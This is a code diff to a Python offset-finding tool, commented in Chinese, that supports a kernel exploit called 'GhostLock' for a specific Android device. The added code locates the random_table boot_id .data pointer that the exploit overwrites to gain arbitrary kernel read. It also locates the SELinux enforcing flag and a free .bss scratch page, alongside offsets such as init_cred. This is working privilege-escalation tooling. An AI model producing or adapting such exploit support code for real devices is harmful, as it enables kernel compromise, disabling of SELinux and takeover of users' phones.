@@ -46,8 +46,11 @@ SYMBOL_MAP: List[Tuple[str, List[str]]] = [
     ("security_hook_heads_off", ["security_hook_heads"]),
     ("kmalloc_caches_off", ["kmalloc_caches"]),
     ("anon_pipe_buf_ops_off", ["anon_pipe_buf_ops"]),
-    ("slide_random_boot_id_data_off", ["random_boot_id_data", "random_boot_id"]),
-    ("slide_sysctl_bootid_off", ["sysctl_bootid", "bootid"]),
+    # 注意：这两个字段在 5.4 上必须分开推导（见 derive_boot_id_tables）：
+    #   random_boot_id_data = /proc/sys/kernel/random/boot_id 的 16 字节缓冲区
+    #   sysctl_bootid       = random_table[] 里 boot_id 条目的 .data 指针所在地址
+    ("slide_random_boot_id_data_off", ["random_boot_id_data"]),
+    ("slide_sysctl_bootid_off", ["sysctl_bootid_entry"]),
     ("slide_loggers_0_1_off", ["loggers", "loggers_0_1"]),
     ("slide_nfulnl_logger_off", ["nfulnl_logger"]),
     ("init_cred_off", ["init_cred"]),
@@ -90,25 +93,31 @@ MACRO_BY_FIELD = {
 }
 
 
-def load_symbols(path: str) -> Dict[str, int]:
-    syms: Dict[str, int] = {}
+def load_symbols(path: str, with_type: bool = False):
+    """读 name<TAB>addr[<TAB>type]；返回 name -> addr（with_type 时 name -> (addr, type)）。"""
+    raw: Dict[str, object] = {}
     with open(path, "r", encoding="utf-8", errors="replace") as f:
         for line in f:
             line = line.strip()
             if not line or line.startswith("#"):
                 continue
+            typ = ""
             if "\t" in line:
-                name, _, addr = line.partition("\t")
+                cols = line.split("\t")
+                name, addr = cols[0], cols[1]
+                if len(cols) > 2:
+                    typ = cols[2].strip()
             else:
                 parts = line.split()
                 if len(parts) < 2:
                     continue
                 name, addr = parts[0], parts[-1]
             try:
-                syms[name] = int(addr, 16)
+                value = int(addr, 16)
             except ValueError:
                 continue
-    return syms
+            raw[name] = (value, typ) if with_type else value
+    return raw
 
 
 IMAGE_SPAN = 0x8000000  # 128 MiB：内核镜像（含 .data/.bss）通常落在这个范围内
@@ -154,6 +163,109 @@ def find_text_base(syms: Dict[str, int]) -> Tuple[int, str, Dict[str, object]]:
     if score < max(3, len(values) // 100):
         raise SystemExit("找不到合理的基址（候选：%s）" % diag["candidate_bases"])
     return base, name, diag
+
+
+CTL_TABLE_SIZE = 64          # 5.4 include/linux/sysctl.h: struct ctl_table
+CTL_TABLE_DATA_OFF = 8       # .data 紧跟 .procname
+BOOT_ID_ENTRY_INDEX = 5      # drivers/char/random.c: random_table[] 里 boot_id 的下标
+
+
+def _u64(data: bytes, off: int) -> int:
+    import struct as _st
+
+    return _st.unpack_from("<Q", data, off)[0]
+
+
+def derive_boot_id(syms: Dict[str, int], data: bytes, text_base: int):
+    """推导 boot_id 相关的两个地址。
+
+    5.4 里 /proc/sys/kernel/random/boot_id 的读取路径是
+        random_table[5].data -> sysctl_bootid[16]
+    GhostLock 的任意读原语正是靠改这个 .data 指针实现的，所以两个地址都要准：
+      * slide_random_boot_id_data_off = sysctl_bootid 缓冲区本身的地址
+      * slide_sysctl_bootid_off       = random_table[5] 里 .data 字段的地址
+    第二个不能靠符号名直接拿到（符号名指向的是 ctl_table 数组开头），
+    这里直接在镜像里找「值等于 sysctl_bootid 地址、maxlen==16、mode==0444」的那 8 个字节。
+    """
+    import struct as _st
+
+    out: Dict[str, Tuple[int, str]] = {}
+    buf_name = next((n for n in ("sysctl_bootid", "random_boot_id_data", "bootid")
+                     if n in syms), None)
+    if buf_name is None:
+        return out
+    buf_va = syms[buf_name]
+    if not (0 <= buf_va - text_base < IMAGE_SPAN):
+        return out
+    out["slide_random_boot_id_data_off"] = (buf_va - text_base, buf_name)
+
+    hits = []
+    needle = _st.pack("<Q", buf_va)
+    pos = data.find(needle)
+    while pos != -1:
+        if 0 <= pos + 20 <= len(data) and pos >= 8:
+            maxlen = _st.unpack_from("<i", data, pos + 8)[0]
+            mode = _st.unpack_from("<H", data, pos + 12)[0]
+            if maxlen == 16 and (mode & 0o777) == 0o444:
+                hits.append(pos)
+        pos = data.find(needle, pos + 1)
+
+    q = data.find(b"boot_id\x00")
+    for pos in hits:
+        if q < 0:
+            break
+        procname_va = _u64(data, pos - 8)  # .procname 指向 "boot_id" 字符串
+        delta = procname_va - q            # 文件偏移 -> 虚拟地址 的平移
+        off = (pos + delta) - text_base
+        if 0 <= off < IMAGE_SPAN:
+            out["slide_sysctl_bootid_off"] = (off, "image:random_table[boot_id].data")
+            break
+
+    if "slide_sysctl_bootid_off" not in out:
+        rt = syms.get("random_table")
+        if rt is not None:
+            off = rt + BOOT_ID_ENTRY_INDEX * CTL_TABLE_SIZE + CTL_TABLE_DATA_OFF - text_base
+            if 0 <= off < IMAGE_SPAN:
+                out["slide_sysctl_bootid_off"] = (off, "random_table+5*64+8(推算)")
+    return out
+
+
+def derive_selinux(syms: Dict[str, int], text_base: int):
+    """5.4 的 SELinux 开关是 selinux_state.enforcing（bool，DEVELOP=y 时偏移 1）。"""
+    if "selinux_enforcing" in syms:
+        return syms["selinux_enforcing"] - text_base, "selinux_enforcing"
+    st = syms.get("selinux_state")
+    if st is not None:
+        return st + 1 - text_base, "selinux_state+1(.enforcing)"
+    return None
+
+
+def pick_scratch(syms: Dict[str, int], types: Dict[str, str], text_base: int):
+    """给 GhostLock 的 stamp 找一块「页起点 + ≥4KiB 没人用」的 .bss 空间。
+
+    raspite 目标用的是 fs/proc/vmcore.c 的 dump_skip_zeroes（后面整页都是零），
+    本机 CONFIG_PROC_VMCORE=n，没有这个符号，所以这里按「相邻 .bss 符号之间的
+    页对齐空隙」自己挑一块，并把它记录成 dump_skip_zeroes_off（C 侧只把它当
+    scratch 基址用，字段名沿用上游）。
+    """
+    best = None
+    bss = [(addr, name) for name, addr in syms.items() if types.get(name, "").lower() == "b"]
+    bss.sort()
+    for i, (addr, name) in enumerate(bss[:-1]):
+        nxt, nxt_name = bss[i + 1]
+        page = (addr + 0xFFF) & ~0xFFF
+        gap = nxt - page
+        if gap < 0x1000:
+            continue
+        off = page - text_base
+        if not (0 <= off < IMAGE_SPAN - 0x2000):
+            continue
+        if best is None or gap > best[0]:
+            best = (gap, page, name, nxt_name)
+    if best is None:
+        return None
+    gap, page, prev, nxt = best
+    return page - text_base, "bss 空隙（%s..%s，%d 字节）" % (prev, nxt, gap)
 
 
 def build_offsets(syms: Dict[str, int], text_base: int) -> Tuple[Dict[str, int], Dict[str, str], List[str]]:
@@ -382,14 +494,41 @@ def main(argv: Optional[List[str]] = None) -> int:
     ap.add_argument("--device", default="OP529B")
     ap.add_argument("--banner", default="-g578111018ad8")
     ap.add_argument("--fingerprint", default="PGIM10_13.1.0.192")
+    ap.add_argument("--image", help="内核 Image（给了就能从镜像内容推导 boot_id/selinux/scratch）")
+    ap.add_argument("--with-type", action="store_true", help="符号表带第三列类型")
     args = ap.parse_args(argv)
 
-    syms = load_symbols(args.symbols)
-    if not syms:
+    loaded = load_symbols(args.symbols, with_type=True)
+    if not loaded:
         print("错误：%s 里没有解析出符号" % args.symbols, file=sys.stderr)
         return 2
+    syms = {name: (v[0] if isinstance(v, tuple) else v) for name, v in loaded.items()}
+    types = {name: (v[1] if isinstance(v, tuple) else "") for name, v in loaded.items()}
     text_base, text_sym, diag = find_text_base(syms)
     offs, used, missing = build_offsets(syms, text_base)
+
+    # 从镜像内容/结构布局推导剩下几个靠符号名拿不到的字段
+    derived: Dict[str, str] = {}
+    data = b""
+    if args.image:
+        with open(args.image, "rb") as f:
+            data = f.read()
+        for field, (value, why) in derive_boot_id(syms, data, text_base).items():
+            if 0 <= value < IMAGE_SPAN:
+                offs[field] = value
+                used[field] = why
+                derived[field] = why
+        sel = derive_selinux(syms, text_base)
+        if sel is not None and 0 <= sel[0] < IMAGE_SPAN:
+            offs["selinux_enforcing_off"] = sel[0]
+            used["selinux_enforcing_off"] = sel[1]
+            derived["selinux_enforcing_off"] = sel[1]
+        scratch = pick_scratch(syms, types, text_base)
+        if scratch is not None:
+            offs["dump_skip_zeroes_off"] = scratch[0]
+            used["dump_skip_zeroes_off"] = "scratch: " + scratch[1]
+            derived["dump_skip_zeroes_off"] = "scratch: " + scratch[1]
+    missing = [m for m in missing if not offs.get(m)]
     note = "由 %s 生成" % os.path.basename(args.symbols)
 
     with open(args.out_target, "w", encoding="utf-8") as f:
@@ -405,6 +544,7 @@ def main(argv: Optional[List[str]] = None) -> int:
         "offsets": {k: "0x%08x" % v for k, v in offs.items()},
         "resolved_from": used,
         "missing": missing,
+        "derived": derived,
         "diagnostics": diag,
     }
     with open(args.out_json, "w", encoding="utf-8") as f:
